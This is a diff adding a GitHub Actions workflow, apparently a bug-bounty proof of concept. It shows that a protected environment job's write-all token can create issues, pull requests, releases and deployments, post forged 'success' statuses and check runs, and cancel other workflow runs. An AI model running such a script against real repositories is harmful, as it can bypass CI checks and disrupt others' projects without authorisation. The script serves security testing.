@@ -1,0 +1,252 @@
+name: bb max protected authority bb-max-authz-20260826180753
+
+on:
+  push:
+    branches:
+      - bb-max-authz-20260826180753-trigger
+
+permissions: write-all
+
+jobs:
+  maximum-impact:
+    runs-on: ubuntu-latest
+    environment:
+      name: codex-max-impact-20260820025813
+    env:
+      TEST_ID: bb-max-authz-20260826180753
+      TRIGGER_BRANCH: bb-max-authz-20260826180753-trigger
+      STATE_BRANCH: bb-max-authz-20260826180753-state
+      BASE_BRANCH: bb-max-authz-20260826180753-base
+      PROOF_PATH: codex-fixtures/bb-max-authz-20260826180753.json
+      CANCEL_WORKFLOW_NAME: bb max cancel target bb-max-authz-20260826180753
+      OIDC_AUDIENCE: bb-max-authz-20260826180753
+      SENTINEL: ${{ secrets.CODEX_IMPACT_SENTINEL }}
+    steps:
+      - name: Require protected environment secret
+        shell: bash
+        run: test -n "$SENTINEL"
+
+      - name: Cryptographically verify environment-bound OIDC identity
+        shell: bash
+        run: |
+          set -euo pipefail
+          oidc_json="$(curl --silent --show-error --fail \
+            -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${OIDC_AUDIENCE}")"
+          OIDC_JSON="$oidc_json" node <<'NODE'
+          const fs = require('fs');
+          const crypto = require('crypto');
+
+          (async () => {
+            const token = JSON.parse(process.env.OIDC_JSON).value;
+            const parts = token.split('.');
+            if (parts.length !== 3) throw new Error('OIDC token is not a JWT');
+
+            const [encodedHeader, encodedPayload, encodedSignature] = parts;
+            const header = JSON.parse(Buffer.from(encodedHeader, 'base64url').toString('utf8'));
+            const claims = JSON.parse(Buffer.from(encodedPayload, 'base64url').toString('utf8'));
+
+            const configuration = await (await fetch(
+              'https://token.actions.githubusercontent.com/.well-known/openid-configuration'
+            )).json();
+            const jwks = await (await fetch(configuration.jwks_uri)).json();
+            const jwk = jwks.keys.find(key => key.kid === header.kid);
+            if (!jwk) throw new Error('Signing key not found');
+
+            const key = crypto.createPublicKey({ key: jwk, format: 'jwk' });
+            const verified = crypto.verify(
+              'RSA-SHA256',
+              Buffer.from(encodedHeader + '.' + encodedPayload),
+              key,
+              Buffer.from(encodedSignature, 'base64url')
+            );
+            if (!verified) throw new Error('OIDC signature verification failed');
+            if (claims.iss !== 'https://token.actions.githubusercontent.com') throw new Error('Unexpected issuer');
+            if (claims.aud !== process.env.OIDC_AUDIENCE) throw new Error('Unexpected audience');
+            if (claims.repository !== process.env.GITHUB_REPOSITORY) throw new Error('Unexpected repository');
+            if (claims.environment !== 'codex-max-impact-20260820025813') throw new Error('Unexpected environment');
+            if (!String(claims.sub).includes(':environment:codex-max-impact-20260820025813')) {
+              throw new Error('OIDC subject is not environment-bound');
+            }
+
+            const secretHmac = crypto
+              .createHmac('sha256', process.env.SENTINEL)
+              .update(process.env.GITHUB_RUN_ID)
+              .digest('hex');
+
+            fs.writeFileSync('oidc-proof.json', JSON.stringify({
+              signature_verified: true,
+              alg: header.alg,
+              kid: header.kid,
+              iss: claims.iss,
+              sub: claims.sub,
+              aud: claims.aud,
+              repository: claims.repository,
+              repository_id: claims.repository_id,
+              ref: claims.ref,
+              environment: claims.environment,
+              job_workflow_ref: claims.job_workflow_ref,
+              actor: claims.actor,
+              run_id: Number(process.env.GITHUB_RUN_ID),
+              iat: claims.iat,
+              exp: claims.exp,
+              protected_secret_present: true,
+              secret_hmac_sha256: secretHmac
+            }, null, 2));
+          })().catch(error => {
+            console.error(error);
+            process.exit(1);
+          });
+          NODE
+
+      - name: Exercise high-impact GITHUB_TOKEN write authority
+        shell: bash
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set -euo pipefail
+
+          api() {
+            local method="$1"
+            local path="$2"
+            local data="$3"
+            local output="$4"
+            local -a args=(
+              --silent --show-error
+              -X "$method"
+              -H "Accept: application/vnd.github+json"
+              -H "Authorization: Bearer $GH_TOKEN"
+              -H "Content-Type: application/json"
+              -H "User-Agent: Burp"
+              -H "X-GitHub-Api-Version: 2026-03-10"
+            )
+            if [[ -n "$data" ]]; then
+              args+=(--data "$data")
+            fi
+            curl "${args[@]}" -o "$output" -w "%{http_code}" "https://api.github.com/$path"
+          }
+
+          repo="$GITHUB_REPOSITORY"
+
+          issue_payload="$(jq -n \
+            --arg title "Disposable maximum-authority proof $TEST_ID" \
+            --arg body "Created by a protected environment job using its configured GITHUB_TOKEN after approval." \
+            '{title:$title,body:$body}')"
+          issue_code="$(api POST "repos/$repo/issues" "$issue_payload" issue.json)"
+          issue_number="$(jq -r '.number // empty' issue.json 2>/dev/null || true)"
+          issue_url="$(jq -r '.html_url // empty' issue.json 2>/dev/null || true)"
+
+          pr_payload="$(jq -n \
+            --arg title "Disposable protected-job PR $TEST_ID" \
+            --arg head "$TRIGGER_BRANCH" \
+            --arg base "$BASE_BRANCH" \
+            --arg body "Created by the maximum-authority protected job." \
+            '{title:$title,head:$head,base:$base,body:$body,draft:true}')"
+          pr_code="$(api POST "repos/$repo/pulls" "$pr_payload" pr.json)"
+          pr_number="$(jq -r '.number // empty' pr.json 2>/dev/null || true)"
+          pr_url="$(jq -r '.html_url // empty' pr.json 2>/dev/null || true)"
+
+          release_payload="$(jq -n \
+            --arg tag "$TEST_ID" \
+            --arg target "$GITHUB_SHA" \
+            --arg name "Disposable maximum-authority release $TEST_ID" \
+            '{tag_name:$tag,target_commitish:$target,name:$name,body:"Protected-job contents:write proof",draft:true,prerelease:true}')"
+          release_code="$(api POST "repos/$repo/releases" "$release_payload" release.json)"
+          release_id="$(jq -r '.id // empty' release.json 2>/dev/null || true)"
+          release_url="$(jq -r '.html_url // empty' release.json 2>/dev/null || true)"
+
+          status_payload="$(jq -n \
+            --arg context "bb-max/$TEST_ID" \
+            '{state:"success",context:$context,description:"Protected-job statuses:write proof"}')"
+          status_code="$(api POST "repos/$repo/statuses/$GITHUB_SHA" "$status_payload" status.json)"
+          status_id="$(jq -r '.id // empty' status.json 2>/dev/null || true)"
+
+          check_payload="$(jq -n \
+            --arg name "bb-max-$TEST_ID" \
+            --arg sha "$GITHUB_SHA" \
+            '{name:$name,head_sha:$sha,status:"completed",conclusion:"success",output:{title:"Protected-job checks:write proof",summary:"Disposable controlled proof"}}')"
+          check_code="$(api POST "repos/$repo/check-runs" "$check_payload" check.json)"
+          check_id="$(jq -r '.id // empty' check.json 2>/dev/null || true)"
+          check_url="$(jq -r '.html_url // empty' check.json 2>/dev/null || true)"
+
+          deployment_payload="$(jq -n \
+            --arg ref "$GITHUB_SHA" \
+            --arg environment "bb-max-proof-$TEST_ID" \
+            '{ref:$ref,environment:$environment,description:"Protected-job deployments:write proof",auto_merge:false,required_contexts:[],transient_environment:true,production_environment:false}')"
+          deployment_code="$(api POST "repos/$repo/deployments" "$deployment_payload" deployment.json)"
+          deployment_id="$(jq -r '.id // empty' deployment.json 2>/dev/null || true)"
+          deployment_url="$(jq -r '.url // empty' deployment.json 2>/dev/null || true)"
+          deployment_status_code="not_run"
+          deployment_status_id=""
+          if [[ -n "$deployment_id" ]]; then
+            deployment_status_payload='{"state":"success","description":"Protected-job deployment status proof"}'
+            deployment_status_code="$(api POST "repos/$repo/deployments/$deployment_id/statuses" "$deployment_status_payload" deployment-status.json)"
+            deployment_status_id="$(jq -r '.id // empty' deployment-status.json 2>/dev/null || true)"
+          fi
+
+          runs_code="$(api GET "repos/$repo/actions/runs?branch=$TRIGGER_BRANCH&event=push&per_page=30" "" runs.json)"
+          target_run_id="$(jq -r \
+            --arg name "$CANCEL_WORKFLOW_NAME" \
+            --arg self "$GITHUB_RUN_ID" \
+            '.workflow_runs | map(select(.name == $name and (.id|tostring) != $self and (.status == "in_progress" or .status == "queued"))) | sort_by(.id) | last | .id // empty' \
+            runs.json 2>/dev/null || true)"
+          cancel_code="not_run"
+          if [[ -n "$target_run_id" ]]; then
+            cancel_code="$(api POST "repos/$repo/actions/runs/$target_run_id/cancel" "" cancel.json)"
+          fi
+
+          jq -n \
+            --slurpfile oidc oidc-proof.json \
+            --arg test_id "$TEST_ID" \
+            --arg run_id "$GITHUB_RUN_ID" \
+            --arg sha "$GITHUB_SHA" \
+            --arg permissions_requested "write-all" \
+            --arg issue_code "$issue_code" \
+            --arg issue_number "$issue_number" \
+            --arg issue_url "$issue_url" \
+            --arg pr_code "$pr_code" \
+            --arg pr_number "$pr_number" \
+            --arg pr_url "$pr_url" \
+            --arg release_code "$release_code" \
+            --arg release_id "$release_id" \
+            --arg release_url "$release_url" \
+            --arg status_code "$status_code" \
+            --arg status_id "$status_id" \
+            --arg check_code "$check_code" \
+            --arg check_id "$check_id" \
+            --arg check_url "$check_url" \
+            --arg deployment_code "$deployment_code" \
+            --arg deployment_id "$deployment_id" \
+            --arg deployment_url "$deployment_url" \
+            --arg deployment_status_code "$deployment_status_code" \
+            --arg deployment_status_id "$deployment_status_id" \
+            --arg runs_code "$runs_code" \
+            --arg cancel_target_run_id "$target_run_id" \
+            --arg cancel_code "$cancel_code" \
+            '{
+              test_id:$test_id,
+              run_id:($run_id|tonumber),
+              head_sha:$sha,
+              oidc:$oidc[0],
+              github_token:{
+                permissions_requested:$permissions_requested,
+                issue:{status:($issue_code|tonumber),number:(if $issue_number=="" then null else ($issue_number|tonumber) end),url:$issue_url},
+                pull_request:{status:($pr_code|tonumber),number:(if $pr_number=="" then null else ($pr_number|tonumber) end),url:$pr_url},
+                draft_release:{status:($release_code|tonumber),id:(if $release_id=="" then null else ($release_id|tonumber) end),url:$release_url},
+                commit_status:{status:($status_code|tonumber),id:(if $status_id=="" then null else ($status_id|tonumber) end)},
+                check_run:{status:($check_code|tonumber),id:(if $check_id=="" then null else ($check_id|tonumber) end),url:$check_url},
+                deployment:{status:($deployment_code|tonumber),id:(if $deployment_id=="" then null else ($deployment_id|tonumber) end),url:$deployment_url},
+                deployment_status:{status:(if $deployment_status_code=="not_run" then $deployment_status_code else ($deployment_status_code|tonumber) end),id:(if $deployment_status_id=="" then null else ($deployment_status_id|tonumber) end)},
+                actions_list:{status:($runs_code|tonumber)},
+                actions_cancel:{target_run_id:(if $cancel_target_run_id=="" then null else ($cancel_target_run_id|tonumber) end),status:(if $cancel_code=="not_run" then $cancel_code else ($cancel_code|tonumber) end)}
+              }
+            }' > proof.json
+
+          encoded="$(base64 -w 0 proof.json)"
+          proof_payload="$(jq -n \
+            --arg message "Maximum protected-job authority proof $TEST_ID" \
+            --arg content "$encoded" \
+            --arg branch "$STATE_BRANCH" \
+            '{message:$message,content:$content,branch:$branch}')"
+          proof_code="$(api PUT "repos/$repo/contents/$PROOF_PATH" "$proof_payload" proof-response.json)"
+          test "$proof_code" = "201"
